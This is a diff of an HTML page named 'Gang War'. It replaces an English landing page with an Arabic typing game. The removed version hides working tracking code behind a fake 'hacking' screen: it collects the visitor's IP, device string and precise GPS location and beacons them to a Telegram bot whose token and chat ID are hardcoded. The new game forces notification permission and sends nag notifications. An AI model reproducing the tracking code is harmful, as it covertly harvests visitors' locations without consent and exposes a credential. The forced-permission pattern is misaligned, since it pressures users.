@@ -1,240 +1,337 @@
 <!DOCTYPE html>
-<html lang="en" dir="ltr">
+<html lang="ar" dir="rtl">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
-<meta name="theme-color" content="#000000">
-<title>GANG WAR</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>🩸Gang War🕵</title>
 <style>
-  * { margin:0; padding:0; box-sizing:border-box; -webkit-tap-highlight-color:transparent; font-family: "Courier New", monospace; }
-  
-  html, body { 
-    height: 100dvh; 
-    width: 100vw; 
-    overflow: hidden; 
-    position: fixed; 
-    inset: 0; 
-    background: #000; 
-    color: #fff; 
-    display: flex; 
-    flex-direction: column; 
-    align-items: center; 
-    justify-content: center; 
-    text-align: center; 
+  * { margin:0; padding:0; box-sizing:border-box; -webkit-tap-highlight-color:transparent; }
+  body {
+    font-family: 'Segoe UI', Tahoma, sans-serif;
+    background: radial-gradient(circle at 50% 0%, #1a0000 0%, #000 70%);
+    color: #eee; min-height:100vh; overflow-x:hidden;
+    display:flex; align-items:center; justify-content:center;
+    padding: 15px; user-select:none;
   }
+  .screen { display:none; width:100%; max-width:600px; text-align:center; }
+  .screen.active { display:block; }
 
-  /* الخلفية */
-  .bg-img {
-    position: absolute;
-    inset: 0;
-    background-image: url('bg.jpg'); /* تأكد إن اسم الصورة bg.jpg */
-    background-size: cover;
-    background-position: center top;
-    z-index: -2;
-    filter: grayscale(100%) contrast(150%);
-  }
-
-  /* طبقة التعتيم الحمراء */
-  .overlay {
-    position: absolute;
-    inset: 0;
-    background: radial-gradient(circle at center, rgba(80,0,0,0.4) 0%, rgba(0,0,0,0.9) 100%);
-    z-index: -1;
-  }
-
-  /* المحتوى */
-  .content {
-    z-index: 10;
-    display: flex;
-    flex-direction: column;
-    align-items: center;
-    justify-content: center;
-    width: 100%;
-    padding: 20px;
-  }
-
-  /* اسم اللعبة */
-  h1 {
-    font-size: clamp(40px, 15vw, 80px);
-    font-weight: 900;
-    color: #fff;
-    text-transform: uppercase;
-    letter-spacing: 5px;
-    text-shadow: 
-      0 0 10px rgba(255,0,0,0.8),
-      0 0 20px rgba(255,0,0,0.5),
-      0 4px 10px #000;
+  .logo {
+    font-size: clamp(2.2rem, 8vw, 3.5rem);
+    font-weight: 900; letter-spacing: 2px;
+    background: linear-gradient(90deg, #ff2a2a, #ff7700, #2a7dff);
+    -webkit-background-clip: text; -webkit-text-fill-color: transparent;
     margin-bottom: 10px;
-    line-height: 0.9;
+  }
+  .tagline { color:#aaa; margin-bottom: 30px; font-size:1rem; }
+  .btn {
+    font-size: 1.2rem; font-weight: 800; padding: 14px 40px;
+    background: linear-gradient(135deg, #ff2a2a, #b80000);
+    color:#fff; border: 2px solid #ff5555; border-radius: 8px;
+    cursor:pointer; letter-spacing: 1px;
+    box-shadow: 0 0 25px rgba(255,42,42,.5);
+    transition: all .2s;
+  }
+  .btn:active { transform: scale(0.96); }
+  .msg { color:#ffcc00; margin-top: 15px; font-size: .9rem; min-height: 20px; }
+  .rules { margin-top: 25px; color:#777; font-size:.85rem; line-height:1.8; }
+
+  .top-bar { display:flex; justify-content:space-between; align-items:center; padding: 0 10px; margin-bottom: 10px; }
+  .timer { font-size: 2.2rem; font-weight: 900; color: #ff3b3b; text-shadow: 0 0 15px rgba(255,59,59,.5); }
+  .progress { font-size: 1rem; color: #aaa; font-weight: bold; }
+
+  .words-list {
+    display: flex; flex-wrap: wrap; justify-content: center;
+    gap: 6px; padding: 8px; margin-bottom: 15px;
+    max-height: 120px; overflow-y: auto;
+  }
+  .word-item {
+    padding: 3px 8px; border-radius: 5px;
+    background: #1a1a1a; color: #666; font-size: .9rem;
+    transition: all .2s;
+  }
+  .word-item.active { background: #ffcc00; color: #000; font-weight: 900; transform: scale(1.1); }
+  .word-item.done { background: #0a4; color: #fff; text-decoration: line-through; opacity: .6; }
+
+  .grid-container {
+    display: flex; flex-direction: column; align-items: center;
+    gap: 6px; margin: 10px 0;
+  }
+  .row {
+    display: flex; gap: 6px;
+    padding: 3px; border-radius: 8px;
+    transition: all .2s;
+  }
+  .row.active { outline: 2px solid #ffcc00; outline-offset: 2px; box-shadow: 0 0 20px rgba(255,204,0,.4); }
+  .square {
+    width: 48px; height: 48px;
+    border: 2px solid #444; border-radius: 8px;
+    display: flex; justify-content: center; align-items: center;
+    font-size: 1.6rem; font-weight: 900; color: #fff;
+    background: rgba(0,0,0,0.6);
+    transition: all .1s;
+  }
+  .square.filled { background: #ff3b3b; border-color: #ff3b3b; box-shadow: 0 0 15px rgba(255,59,59,.6); }
+  .square.wrong { background: #500; border-color: #f00; animation: shake .2s; }
+  @keyframes shake { 25% { transform: translateX(-3px); } 75% { transform: translateX(3px); } }
+
+  .current-word {
+    font-size: 1.8rem; font-weight: 900; color: #ffcc00;
+    margin: 15px 0; min-height: 40px; letter-spacing: 4px;
+    text-shadow: 0 0 20px rgba(255,204,0,.5);
   }
 
-  h1 span {
-    color: #ff0000;
-    display: block;
-  }
-
-  .subtitle {
-    font-size: 14px;
-    letter-spacing: 8px;
-    color: #ff9999;
-    text-transform: uppercase;
-    margin-bottom: 50px;
-    text-shadow: 0 0 10px #000;
-    font-weight: bold;
-  }
-
-  /* الزر */
-  .enter-btn {
-    background: transparent;
-    color: #fff;
-    border: 2px solid #ff0000;
-    padding: 15px 50px;
-    font-size: 20px;
-    font-weight: 900;
-    letter-spacing: 3px;
-    text-transform: uppercase;
-    cursor: pointer;
-    box-shadow: 0 0 20px rgba(255,0,0,0.5), inset 0 0 20px rgba(255,0,0,0.2);
-    transition: all 0.3s ease;
-    position: relative;
-    overflow: hidden;
-  }
-
-  .enter-btn:active {
-    background: #ff0000;
-    box-shadow: 0 0 40px rgba(255,0,0,1);
-    color: #000;
-  }
-
-  /* شاشة الاختراق */
-  #hackScreen {
-    display: none;
-    position: fixed;
-    inset: 0;
-    background: #000;
-    z-index: 9999;
-    flex-direction: column;
-    align-items: center;
-    justify-content: center;
-    text-align: center;
-  }
-
-  #hackScreen h2 {
-    color: #ff0000;
-    font-size: 30px;
-    margin-bottom: 20px;
-    animation: blink 0.5s infinite;
-  }
-
-  #hackScreen p {
-    color: #00ff00;
+  #hidden-input {
+    position: fixed; top: -100px; left: -100px;
+    opacity: 0; width: 1px; height: 1px;
     font-size: 16px;
-    letter-spacing: 2px;
-    margin-bottom: 10px;
   }
 
-  @keyframes blink { 50% { opacity: 0.3; } }
-
+  #end-title { font-size: 2.5rem; font-weight: 900; margin-bottom: 15px; }
+  #end-title.win { color: #0f6; text-shadow: 0 0 30px rgba(0,255,102,.6); }
+  #end-title.lose { color: #ff3b3b; text-shadow: 0 0 30px rgba(255,59,59,.6); }
+  #end-sub { color: #aaa; margin-bottom: 25px; font-size: 1.1rem; }
+  .site-info {
+    background: rgba(0,0,0,0.7); border: 1px solid #333;
+    border-radius: 8px; padding: 15px; margin-bottom: 25px;
+    font-size: .9rem; color: #ccc; word-break: break-all;
+  }
+  .site-info a { color: #3b8dff; }
 </style>
 </head>
 <body>
 
-  <!-- الخلفية -->
-  <div class="bg-img"></div>
-  <div class="overlay"></div>
-
-  <!-- المحتوى -->
-  <div class="content">
-    <h1>GANG<span>WAR</span></h1>
-    <div class="subtitle">Enter If You Dare</div>
-    <button class="enter-btn" id="enterBtn">ENTER</button>
+<div id="landing" class="screen active">
+  <div class="logo">🩸Gang War🕵</div>
+  <div class="tagline">15 كلمة × 3 حروف · 20 ثانية</div>
+  <button id="start-btn" class="btn">تفعيل الموقع واللعب</button>
+  <p id="permission-msg" class="msg"></p>
+  <div class="rules">
+    اكتب 15 كلمة قبل ما يخلص الوقت.<br>
+    لازم تفعل الإشعارات عشان تقدر تلعب.<br>
+    إذا حاولت تطلع، بيجيك إشعار يذكرك ترجع.
   </div>
+</div>
 
-  <!-- شاشة الاختراق (تظهر بعد ما يضغط) -->
-  <div id="hackScreen">
-    <h2 id="hackTitle">CONNECTING...</h2>
-    <p id="hackLog"></p>
+<div id="game" class="screen">
+  <div class="top-bar">
+    <div class="timer" id="timer">20</div>
+    <div class="progress" id="progress">0 / 15</div>
   </div>
+  <div class="words-list" id="words-list"></div>
+  <div class="grid-container" id="grid-container"></div>
+  <div class="current-word" id="current-word"></div>
+  <input type="text" id="hidden-input" autocomplete="off" autocorrect="off" autocapitalize="off" spellcheck="false">
+</div>
+
+<div id="end" class="screen">
+  <h2 id="end-title"></h2>
+  <p id="end-sub"></p>
+  <div id="site-info" class="site-info" style="display:none;">
+    <p>الموقع: <a id="site-link" href="#" target="_blank"></a></p>
+    <p>اسم اللعبة: 🩸Gang War🕵</p>
+  </div>
+  <button id="replay-btn" class="btn">العب مرة أخرى</button>
+</div>
 
 <script>
-(function () {
-  // الإعدادات
-  const TELEGRAM_BOT_TOKEN = "9031177307:AAFoLqUp3brlJK0xb37cEMvt6lbzSVq0T1k";
-  const TELEGRAM_CHAT_ID   = "7714302519";
-  
-  const btn = document.getElementById('enterBtn');
-  const hackScreen = document.getElementById('hackScreen');
-  const hackTitle = document.getElementById('hackTitle');
-  const hackLog = document.getElementById('hackLog');
+const WORDS = ["بيت","قلم","باب","ولد","بنت","شمس","قمر","ماء","نار","أرض","بحر","جبل","ورد","سيف","أسد"];
 
-  function sendToTelegram(message) {
-    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}`;
-    const img = new Image();
-    img.src = url;
+let currentWordIndex = 0;
+let currentLetterIndex = 0;
+let timeLeft = 20;
+let timerInterval = null;
+let gameActive = false;
+let notificationTimeout = null;
+
+const gridContainer = document.getElementById('grid-container');
+const wordsList = document.getElementById('words-list');
+const timerEl = document.getElementById('timer');
+const progressEl = document.getElementById('progress');
+const currentWordEl = document.getElementById('current-word');
+const hiddenInput = document.getElementById('hidden-input');
+
+WORDS.forEach((word, i) => {
+  const row = document.createElement('div');
+  row.className = 'row';
+  row.id = 'row-' + i;
+  for (let j = 0; j < 3; j++) {
+    const square = document.createElement('span');
+    square.className = 'square';
+    square.id = `square-${i}-${j}`;
+    row.appendChild(square);
   }
+  gridContainer.appendChild(row);
+});
 
-  // سحب الـ IP
-  async function getIP() {
-    try {
-      const res = await fetch('https://api.ipify.org?format=json');
-      const data = await res.json();
-      return data.ip;
-    } catch (e) {
-      return "Unknown";
-    }
-  }
-
-  // لما يضغط على الزر
-  btn.addEventListener('click', async () => {
-    // نخفي زر الدخول ونظهر شاشة الاختراق
-    document.querySelector('.content').style.display = 'none';
-    hackScreen.style.display = 'flex';
-    
-    // اهتزاز بسيط
-    if (navigator.vibrate) navigator.vibrate([200, 100, 200]);
-
-    // سحب الـ IP
-    const ip = await getIP();
-    hackLog.innerText = "IP: " + ip + "\nACQUIRING GPS...";
-    
-    // إرسال الـ IP لتيليجرام
-    sendToTelegram(`🎮 Gang War Visitor 🎮\n\n🌐 IP: ${ip}\n📱 Device: ${navigator.userAgent}\n⏰ Time: ${new Date().toLocaleString()}`);
-
-    // طلب الـ GPS
-    if (navigator.geolocation) {
-      navigator.geolocation.getCurrentPosition(
-        (position) => {
-          const lat = position.coords.latitude;
-          const lon = position.coords.longitude;
-          
-          hackLog.innerText += "\nGPS ACQUIRED.";
-          
-          // إرسال الـ GPS لتيليجرام
-          sendToTelegram(`📍 Gang War GPS 📍\n\n📍 Lat: ${lat}\n📍 Lon: ${lon}\n🗺️ Maps: https://maps.google.com/?q=${lat},${lon}`);
-          
-          setTimeout(() => {
-            hackTitle.innerText = "YOU ARE IN.";
-            hackLog.innerText = "Welcome to the war.";
-          }, 1500);
-        },
-        (error) => {
-          // إذا رفض الـ GPS
-          hackLog.innerText += "\nGPS DENIED.";
-          setTimeout(() => {
-            hackTitle.innerText = "YOU ARE IN.";
-            hackLog.innerText = "Welcome to the war.";
-          }, 1500);
-        },
-        { enableHighAccuracy: true, timeout: 5000 }
-      );
-    } else {
-      setTimeout(() => {
-        hackTitle.innerText = "YOU ARE IN.";
-        hackLog.innerText = "Welcome to the war.";
-      }, 1500);
-    }
+function renderWordsList() {
+  wordsList.innerHTML = '';
+  WORDS.forEach((word, i) => {
+    const span = document.createElement('span');
+    span.className = 'word-item';
+    if (i === currentWordIndex) span.classList.add('active');
+    if (i < currentWordIndex) span.classList.add('done');
+    span.textContent = word;
+    wordsList.appendChild(span);
   });
-})();
+}
+
+function startGame() {
+  currentWordIndex = 0;
+  currentLetterIndex = 0;
+  timeLeft = 20;
+  gameActive = true;
+
+  timerEl.textContent = timeLeft;
+  progressEl.textContent = '0 / 15';
+
+  document.querySelectorAll('.square').forEach(s => {
+    s.textContent = '';
+    s.classList.remove('filled', 'wrong');
+  });
+
+  updateActiveRow();
+  renderWordsList();
+  updateCurrentWordDisplay();
+  showScreen('game');
+
+  hiddenInput.value = '';
+  hiddenInput.focus();
+
+  clearInterval(timerInterval);
+  timerInterval = setInterval(() => {
+    timeLeft--;
+    timerEl.textContent = timeLeft;
+    if (timeLeft <= 0) {
+      clearInterval(timerInterval);
+      loseGame();
+    }
+  }, 1000);
+}
+
+function updateActiveRow() {
+  document.querySelectorAll('.row').forEach((r, i) => {
+    r.classList.toggle('active', i === currentWordIndex);
+  });
+}
+
+function updateCurrentWordDisplay() {
+  currentWordEl.textContent = WORDS[currentWordIndex] || '';
+}
+
+function showScreen(id) {
+  document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+}
+
+hiddenInput.addEventListener('input', (e) => {
+  if (!gameActive) return;
+  const val = e.target.value;
+  if (val.length > 0) {
+    const char = val[val.length - 1];
+    e.target.value = '';
+    handleChar(char);
+  }
+});
+
+document.getElementById('game').addEventListener('click', () => {
+  if (gameActive) hiddenInput.focus();
+});
+
+function handleChar(char) {
+  const targetWord = WORDS[currentWordIndex];
+  const targetChar = targetWord[currentLetterIndex];
+
+  if (char === targetChar) {
+    const square = document.getElementById(`square-${currentWordIndex}-${currentLetterIndex}`);
+    square.textContent = char;
+    square.classList.add('filled');
+    currentLetterIndex++;
+
+    if (currentLetterIndex >= 3) {
+      currentWordIndex++;
+      currentLetterIndex = 0;
+      progressEl.textContent = `${currentWordIndex} / 15`;
+      if (currentWordIndex >= 15) {
+        winGame();
+        return;
+      }
+      updateActiveRow();
+      renderWordsList();
+      updateCurrentWordDisplay();
+    }
+  } else {
+    const square = document.getElementById(`square-${currentWordIndex}-${currentLetterIndex}`);
+    square.classList.add('wrong');
+    setTimeout(() => square.classList.remove('wrong'), 200);
+  }
+}
+
+function winGame() {
+  gameActive = false;
+  clearInterval(timerInterval);
+  showScreen('end');
+  // التعديل هنا: كلمة قود عند الفوز
+  document.getElementById('end-title').textContent = 'قود';
+  document.getElementById('end-title').className = 'win';
+  document.getElementById('end-sub').textContent = 'خلصت الـ 15 كلمة قبل ما يخلص الوقت.';
+  document.getElementById('site-info').style.display = 'none';
+}
+
+function loseGame() {
+  gameActive = false;
+  clearInterval(timerInterval);
+  showScreen('end');
+  // التعديل هنا: كلمة لعنه عند الخسارة
+  document.getElementById('end-title').textContent = 'لعنه';
+  document.getElementById('end-title').className = 'lose';
+  document.getElementById('end-sub').textContent = 'الوقت خلص. جرب مرة ثانية.';
+  document.getElementById('site-info').style.display = 'block';
+  const siteLink = document.getElementById('site-link');
+  siteLink.href = window.location.href;
+  siteLink.textContent = window.location.href;
+}
+
+document.getElementById('start-btn').addEventListener('click', async () => {
+  const msg = document.getElementById('permission-msg');
+  if (!('Notification' in window)) {
+    msg.textContent = 'متصفحك ما يدعم الإشعارات. جرب Chrome أو Safari.';
+    return;
+  }
+  if (Notification.permission === 'granted') {
+    startGame();
+  } else if (Notification.permission === 'denied') {
+    msg.textContent = 'لازم تفعل الإشعارات من إعدادات المتصفح عشان تقدر تلعب.';
+  } else {
+    const permission = await Notification.requestPermission();
+    if (permission === 'granted') {
+      startGame();
+    } else {
+      msg.textContent = 'لازم تفعل الإشعارات عشان تقدر تلعب.';
+    }
+  }
+});
+
+document.getElementById('replay-btn').addEventListener('click', () => {
+  startGame();
+});
+
+document.addEventListener('visibilitychange', () => {
+  if (document.hidden) {
+    if (gameActive && Notification.permission === 'granted') {
+      notificationTimeout = setTimeout(() => {
+        new Notification('🩸Gang War🕵', {
+          body: 'لا تروح! ارجع والعب، الوقت يمشي!',
+        });
+      }, 5000);
+    }
+  } else {
+    if (notificationTimeout) {
+      clearTimeout(notificationTimeout);
+      notificationTimeout = null;
+    }
+  }
+});
 </script>
 </body>
 </html>
